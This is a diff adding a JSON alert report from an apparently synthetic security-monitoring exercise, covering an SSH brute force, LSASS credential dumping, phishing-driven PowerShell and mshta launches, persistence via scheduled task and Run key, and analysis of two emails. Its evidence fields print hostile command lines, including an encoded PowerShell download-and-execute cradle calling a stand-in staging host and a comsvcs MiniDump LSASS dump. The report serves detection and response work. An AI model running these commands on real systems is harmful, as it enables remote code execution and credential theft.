@@ -1,0 +1,500 @@
+{
+  "summary": {
+    "total_events_ingested": 21,
+    "sysmon_events": 10,
+    "ssh_events": 11,
+    "benign_noise_events": 7,
+    "attack_sysmon_events": 6,
+    "total_alerts": 8,
+    "false_positives": 0,
+    "alert_precision_pct": 100.0,
+    "severity_counts": {
+      "CRITICAL": 3,
+      "HIGH": 5,
+      "MEDIUM": 0,
+      "LOW": 0
+    },
+    "mitre_techniques_detected": [
+      "T1003.001",
+      "T1053.005",
+      "T1059.001",
+      "T1110.001",
+      "T1547.001",
+      "T1566.001"
+    ],
+    "emails_analyzed": 2,
+    "phishing_flagged": 1
+  },
+  "alerts": [
+    {
+      "rule_id": "SOC-T1110",
+      "title": "SSH Brute Force with Successful Login (203.0.113.45)",
+      "severity": "CRITICAL",
+      "risk_score": 100,
+      "mitre_id": "T1110.001",
+      "tactic": "Credential Access",
+      "host": "prod-web-01",
+      "user": "backup",
+      "timestamp": "2026-12-25T09:40:10Z",
+      "end_timestamp": "2026-12-25T09:42:12Z",
+      "playbook": "playbooks/PB-001-brute-force.md",
+      "summary": "Detected 7 failed SSH login attempts from 203.0.113.45 targeting [admin, backup, deploy, root, svc_web, ubuntu], followed by a SUCCESSFUL login as 'backup' at 2026-12-25T09:42:12Z.",
+      "evidence": [
+        "Failed password for invalid user root from 203.0.113.45 port 41000 ssh2",
+        "Failed password for invalid user admin from 203.0.113.45 port 41001 ssh2",
+        "Failed password for invalid user ubuntu from 203.0.113.45 port 41002 ssh2",
+        "Failed password for invalid user deploy from 203.0.113.45 port 41003 ssh2",
+        "Failed password for invalid user root from 203.0.113.45 port 41004 ssh2",
+        "Failed password for invalid user backup from 203.0.113.45 port 41005 ssh2",
+        "Accepted password for backup from 203.0.113.45 port 41099 ssh2"
+      ],
+      "iocs": [
+        {
+          "type": "ip",
+          "value": "203.0.113.45"
+        }
+      ],
+      "enrichment": [
+        {
+          "indicator": "203.0.113.45",
+          "type": "ip",
+          "reputation_score": 92,
+          "verdict": "malicious",
+          "source": "offline-threat-intel",
+          "details": "SSH Brute Force Scanner (TEST-NET-3)"
+        }
+      ],
+      "recommended_actions": [
+        "Block source IP 203.0.113.45 at perimeter firewall / fail2ban.",
+        "Reset credentials and revoke SSH keys for compromised account(s).",
+        "Enforce SSH key-only authentication and disable password/root logins."
+      ],
+      "raw_labels": [
+        "attack_t1110",
+        "attack_t1110_success"
+      ],
+      "alert_id": "ALERT-001"
+    },
+    {
+      "rule_id": "SOC-T1003.001-COMSVCS",
+      "title": "comsvcs.dll MiniDump LSASS Attempt on WKSTN-FIN-01",
+      "severity": "CRITICAL",
+      "risk_score": 97,
+      "mitre_id": "T1003.001",
+      "tactic": "Credential Access",
+      "host": "WKSTN-FIN-01",
+      "user": "CORP\\aarav.sharma",
+      "timestamp": "2026-12-25T09:17:35Z",
+      "end_timestamp": "2026-12-25T09:17:35Z",
+      "playbook": "playbooks/PB-003-credential-dumping.md",
+      "summary": "rundll32.exe invoked comsvcs.dll MiniDump to dump process memory (classic LSASS credential-dumping technique).",
+      "evidence": [
+        "Image: C:\\Windows\\System32\\rundll32.exe",
+        "CommandLine: rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 648 C:\\Users\\Public\\lsass.dmp full"
+      ],
+      "iocs": [
+        {
+          "type": "file_path",
+          "value": "C:\\Users\\Public\\lsass.dmp"
+        }
+      ],
+      "enrichment": [],
+      "recommended_actions": [
+        "IMMEDIATELY isolate WKSTN-FIN-01.",
+        "Delete/preserve dump artifact and initiate credential rotation for logged-on accounts.",
+        "Hunt across all endpoints for comsvcs.dll MiniDump command lines."
+      ],
+      "raw_labels": [
+        "attack_t1003"
+      ],
+      "alert_id": "ALERT-002"
+    },
+    {
+      "rule_id": "SOC-T1003.001",
+      "title": "LSASS Memory Access by procdump64.exe on WKSTN-FIN-01",
+      "severity": "CRITICAL",
+      "risk_score": 96,
+      "mitre_id": "T1003.001",
+      "tactic": "Credential Access",
+      "host": "WKSTN-FIN-01",
+      "user": "CORP\\aarav.sharma",
+      "timestamp": "2026-12-25T09:17:12Z",
+      "end_timestamp": "2026-12-25T09:17:12Z",
+      "playbook": "playbooks/PB-003-credential-dumping.md",
+      "summary": "Non-system process C:\\Users\\Public\\procdump64.exe accessed lsass.exe with high-privilege mask 0x1fffff.",
+      "evidence": [
+        "SourceImage: C:\\Users\\Public\\procdump64.exe",
+        "TargetImage: C:\\Windows\\System32\\lsass.exe",
+        "GrantedAccess: 0x1fffff"
+      ],
+      "iocs": [
+        {
+          "type": "file_path",
+          "value": "C:\\Users\\Public\\procdump64.exe"
+        }
+      ],
+      "enrichment": [],
+      "recommended_actions": [
+        "IMMEDIATELY isolate WKSTN-FIN-01 from the network.",
+        "Rotate passwords & revoke Kerberos TGTs (consider double KRBTGT reset if DA exposed).",
+        "Preserve memory dump and collect EDR timeline for IR investigation."
+      ],
+      "raw_labels": [
+        "attack_t1003"
+      ],
+      "alert_id": "ALERT-003"
+    },
+    {
+      "rule_id": "SOC-T1566.001",
+      "title": "Office App Spawned powershell.exe on WKSTN-FIN-01",
+      "severity": "HIGH",
+      "risk_score": 88,
+      "mitre_id": "T1566.001",
+      "tactic": "Initial Access",
+      "host": "WKSTN-FIN-01",
+      "user": "CORP\\aarav.sharma",
+      "timestamp": "2026-12-25T09:14:22Z",
+      "end_timestamp": "2026-12-25T09:14:22Z",
+      "playbook": "playbooks/PB-005-phishing-triage.md",
+      "summary": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE spawned C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe under user CORP\\aarav.sharma, strongly indicating a weaponized phishing attachment or macro.",
+      "evidence": [
+        "Parent: C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "Image: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine: powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AYwBkAG4ALQB1AHAAZABhAHQAZQAtAGMAaABlAGMAawAuAGUAeABhAG0AcABsAGUALwBzAHQAYQBnAGUAMgAuAHAAcwAxACcAKQA=",
+        "Decoded PowerShell Payload: IEX (New-Object Net.WebClient).DownloadString('http://cdn-update-check.example/stage2.ps1')"
+      ],
+      "iocs": [
+        {
+          "type": "ip",
+          "value": "198.51.100.88"
+        },
+        {
+          "type": "domain",
+          "value": "cdn-update-check.example"
+        }
+      ],
+      "enrichment": [
+        {
+          "indicator": "198.51.100.88",
+          "type": "ip",
+          "reputation_score": 96,
+          "verdict": "malicious",
+          "source": "offline-threat-intel",
+          "details": "Known C2 Staging Server (TEST-NET-2)"
+        },
+        {
+          "indicator": "cdn-update-check.example",
+          "type": "domain",
+          "reputation_score": 84,
+          "verdict": "malicious",
+          "source": "offline-threat-intel",
+          "details": "Suspicious Staging Domain"
+        }
+      ],
+      "recommended_actions": [
+        "Isolate endpoint WKSTN-FIN-01 via EDR.",
+        "Locate the originating email/attachment and purge across all mailboxes.",
+        "Block any associated C2 domains or IP addresses at DNS/proxy."
+      ],
+      "raw_labels": [
+        "attack_t1566_t1059"
+      ],
+      "alert_id": "ALERT-004"
+    },
+    {
+      "rule_id": "SOC-T1059.001",
+      "title": "Suspicious Encoded/Hidden PowerShell on WKSTN-FIN-01",
+      "severity": "HIGH",
+      "risk_score": 85,
+      "mitre_id": "T1059.001",
+      "tactic": "Execution",
+      "host": "WKSTN-FIN-01",
+      "user": "CORP\\aarav.sharma",
+      "timestamp": "2026-12-25T09:14:22Z",
+      "end_timestamp": "2026-12-25T09:14:22Z",
+      "playbook": "playbooks/PB-002-suspicious-powershell.md",
+      "summary": "PowerShell launched with obfuscated or hidden execution flags by CORP\\aarav.sharma.",
+      "evidence": [
+        "Parent: C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "CommandLine: powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AYwBkAG4ALQB1AHAAZABhAHQAZQAtAGMAaABlAGMAawAuAGUAeABhAG0AcABsAGUALwBzAHQAYQBnAGUAMgAuAHAAcwAxACcAKQA=",
+        "Decoded PowerShell Payload: IEX (New-Object Net.WebClient).DownloadString('http://cdn-update-check.example/stage2.ps1')"
+      ],
+      "iocs": [
+        {
+          "type": "ip",
+          "value": "198.51.100.88"
+        },
+        {
+          "type": "domain",
+          "value": "cdn-update-check.example"
+        }
+      ],
+      "enrichment": [
+        {
+          "indicator": "198.51.100.88",
+          "type": "ip",
+          "reputation_score": 96,
+          "verdict": "malicious",
+          "source": "offline-threat-intel",
+          "details": "Known C2 Staging Server (TEST-NET-2)"
+        },
+        {
+          "indicator": "cdn-update-check.example",
+          "type": "domain",
+          "reputation_score": 84,
+          "verdict": "malicious",
+          "source": "offline-threat-intel",
+          "details": "Suspicious Staging Domain"
+        }
+      ],
+      "recommended_actions": [
+        "Review decoded PowerShell payload and trace parent process tree.",
+        "Block downloaded stage-2 domains/IPs and quarantine dropped scripts.",
+        "Check for follow-on persistence or credential-access events."
+      ],
+      "raw_labels": [
+        "attack_t1566_t1059"
+      ],
+      "alert_id": "ALERT-005"
+    },
+    {
+      "rule_id": "SOC-T1566.001",
+      "title": "Office App Spawned mshta.exe on WKSTN-HR-03",
+      "severity": "HIGH",
+      "risk_score": 80,
+      "mitre_id": "T1566.001",
+      "tactic": "Initial Access",
+      "host": "WKSTN-HR-03",
+      "user": "CORP\\meera.kulkarni",
+      "timestamp": "2026-12-25T10:04:11Z",
+      "end_timestamp": "2026-12-25T10:04:11Z",
+      "playbook": "playbooks/PB-005-phishing-triage.md",
+      "summary": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE spawned C:\\Windows\\System32\\mshta.exe under user CORP\\meera.kulkarni, strongly indicating a weaponized phishing attachment or macro.",
+      "evidence": [
+        "Parent: C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+        "Image: C:\\Windows\\System32\\mshta.exe",
+        "CommandLine: mshta.exe http://invoice-secure-portal.example/doc.hta"
+      ],
+      "iocs": [
+        {
+          "type": "ip",
+          "value": "192.0.2.77"
+        },
+        {
+          "type": "domain",
+          "value": "invoice-secure-portal.example"
+        }
+      ],
+      "enrichment": [
+        {
+          "indicator": "192.0.2.77",
+          "type": "ip",
+          "reputation_score": 88,
+          "verdict": "malicious",
+          "source": "offline-threat-intel",
+          "details": "Credential Stuffing / Phishing Relay (TEST-NET-1)"
+        },
+        {
+          "indicator": "invoice-secure-portal.example",
+          "type": "domain",
+          "reputation_score": 89,
+          "verdict": "malicious",
+          "source": "offline-threat-intel",
+          "details": "Malware Dropper / Phish"
+        }
+      ],
+      "recommended_actions": [
+        "Isolate endpoint WKSTN-HR-03 via EDR.",
+        "Locate the originating email/attachment and purge across all mailboxes.",
+        "Block any associated C2 domains or IP addresses at DNS/proxy."
+      ],
+      "raw_labels": [
+        "attack_t1566"
+      ],
+      "alert_id": "ALERT-006"
+    },
+    {
+      "rule_id": "SOC-T1053.005",
+      "title": "Scheduled Task Persistence Created on WKSTN-FIN-01",
+      "severity": "HIGH",
+      "risk_score": 78,
+      "mitre_id": "T1053.005",
+      "tactic": "Persistence",
+      "host": "WKSTN-FIN-01",
+      "user": "CORP\\aarav.sharma",
+      "timestamp": "2026-12-25T09:15:08Z",
+      "end_timestamp": "2026-12-25T09:15:08Z",
+      "playbook": "playbooks/PB-004-persistence.md",
+      "summary": "schtasks.exe created a scheduled task referencing a script or user-writable staging path.",
+      "evidence": [
+        "Parent: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine: schtasks.exe /create /tn \"OneDriveSyncHelper\" /tr \"powershell.exe -W Hidden -File C:\\Users\\aarav.sharma\\AppData\\Local\\Temp\\sync.ps1\" /sc onlogon /f"
+      ],
+      "iocs": [],
+      "enrichment": [],
+      "recommended_actions": [
+        "Inspect and remove unauthorized scheduled task via `schtasks /delete`.",
+        "Collect and hash the referenced payload script.",
+        "Audit endpoint for additional persistence mechanisms."
+      ],
+      "raw_labels": [
+        "attack_t1053"
+      ],
+      "alert_id": "ALERT-007"
+    },
+    {
+      "rule_id": "SOC-T1547.001",
+      "title": "Registry Run Key Persistence on WKSTN-FIN-01",
+      "severity": "HIGH",
+      "risk_score": 75,
+      "mitre_id": "T1547.001",
+      "tactic": "Persistence",
+      "host": "WKSTN-FIN-01",
+      "user": "CORP\\aarav.sharma",
+      "timestamp": "2026-12-25T09:15:44Z",
+      "end_timestamp": "2026-12-25T09:15:44Z",
+      "playbook": "playbooks/PB-004-persistence.md",
+      "summary": "Registry autorun key modified to launch binary from user-writable path: C:\\Users\\Public\\updater.exe",
+      "evidence": [
+        "Image: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "TargetObject: HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\AudioDriverUpdate",
+        "Details: C:\\Users\\Public\\updater.exe"
+      ],
+      "iocs": [
+        {
+          "type": "file_path",
+          "value": "C:\\Users\\Public\\updater.exe"
+        }
+      ],
+      "enrichment": [],
+      "recommended_actions": [
+        "Delete unauthorized Registry Run key value.",
+        "Hash and quarantine the referenced binary/script.",
+        "Check SIEM for prior execution or lateral movement."
+      ],
+      "raw_labels": [
+        "attack_t1547"
+      ],
+      "alert_id": "ALERT-008"
+    }
+  ],
+  "phishing_analysis": [
+    {
+      "file": "benign_hr_reminder.eml",
+      "from": "HR Operations <hr@company.example>",
+      "reply_to": "",
+      "to": "aarav.sharma@company.example",
+      "subject": "Holiday Schedule Reminder \u2014 December 2026",
+      "date": "Fri, 25 Dec 2026 07:30:00 +0000",
+      "authentication": {
+        "spf": "pass",
+        "dkim": "pass",
+        "dmarc": "pass"
+      },
+      "urls": [],
+      "ips": [
+        "10.10.0.25"
+      ],
+      "attachments": [],
+      "domain_intel": [
+        {
+          "indicator": "company.example",
+          "type": "domain",
+          "reputation_score": 0,
+          "verdict": "clean",
+          "source": "offline-threat-intel",
+          "details": "No negative reputation found in offline feed"
+        }
+      ],
+      "ip_intel": [],
+      "findings": [],
+      "risk_score": 0,
+      "verdict": "BENIGN",
+      "recommended_action": "No action required; log for baseline.",
+      "mitre_techniques": []
+    },
+    {
+      "file": "phish_urgent_account.eml",
+      "from": "PayPal Security <alerts@paypa1-verify.example>",
+      "reply_to": "support-desk@invoice-secure-portal.example",
+      "to": "aarav.sharma@company.example",
+      "subject": "URGENT: Your corporate payment account is suspended \u2014 verify immediately",
+      "date": "Fri, 25 Dec 2026 09:10:03 +0000",
+      "authentication": {
+        "spf": "fail",
+        "dkim": "fail",
+        "dmarc": "fail"
+      },
+      "urls": [
+        "http://invoice-secure-portal.example/reset",
+        "http://paypa1-verify.example/login?session=verify-9921"
+      ],
+      "ips": [
+        "192.0.2.77"
+      ],
+      "attachments": [
+        {
+          "filename": "Invoice_Q4_2026.pdf.docm",
+          "size_bytes": 52,
+          "sha256": "561c9aa54135b3a16e8d9209975cc108632d045be0e65d6b71adbeb7361d2ea2",
+          "suspicious_extension": true,
+          "double_extension": true,
+          "enrichment": {
+            "indicator": "561c9aa54135b3a16e8d9209975cc108632d045be0e65d6b71adbeb7361d2ea2",
+            "type": "sha256",
+            "reputation_score": 0,
+            "verdict": "unknown",
+            "source": "offline-threat-intel",
+            "details": "Hash not seen in offline feed (configure VIRUSTOTAL_API_KEY for live lookup)"
+          }
+        }
+      ],
+      "domain_intel": [
+        {
+          "indicator": "invoice-secure-portal.example",
+          "type": "domain",
+          "reputation_score": 89,
+          "verdict": "malicious",
+          "source": "offline-threat-intel",
+          "details": "Malware Dropper / Phish"
+        },
+        {
+          "indicator": "paypa1-verify.example",
+          "type": "domain",
+          "reputation_score": 95,
+          "verdict": "malicious",
+          "source": "offline-threat-intel",
+          "details": "Credential Harvesting Phish"
+        }
+      ],
+      "ip_intel": [
+        {
+          "indicator": "192.0.2.77",
+          "type": "ip",
+          "reputation_score": 88,
+          "verdict": "malicious",
+          "source": "offline-threat-intel",
+          "details": "Credential Stuffing / Phishing Relay (TEST-NET-1)"
+        }
+      ],
+      "findings": [
+        "SPF check returned 'fail'",
+        "DKIM check returned 'fail'",
+        "DMARC check returned 'fail'",
+        "From/Reply-To domain mismatch (paypa1-verify.example != invoice-secure-portal.example)",
+        "Phishing urgency/lure keywords detected: urgent, suspended, verify immediately, verify your password, within 24 hours, permanent termination, unusual login",
+        "Possible lookalike/typosquat sender domain: paypa1-verify.example",
+        "Double-extension macro/executable attachment: Invoice_Q4_2026.pdf.docm",
+        "Malicious domain(s) in threat intel: invoice-secure-portal.example, paypa1-verify.example",
+        "Malicious sender/relay IP(s) in threat intel: 192.0.2.77"
+      ],
+      "risk_score": 100,
+      "verdict": "MALICIOUS_PHISH",
+      "recommended_action": "Quarantine email, block sender/domains, purge from all mailboxes, check user clicks & endpoint logs (PB-005).",
+      "mitre_techniques": [
+        "T1566.001",
+        "T1566.002"
+      ]
+    }
+  ]
+}
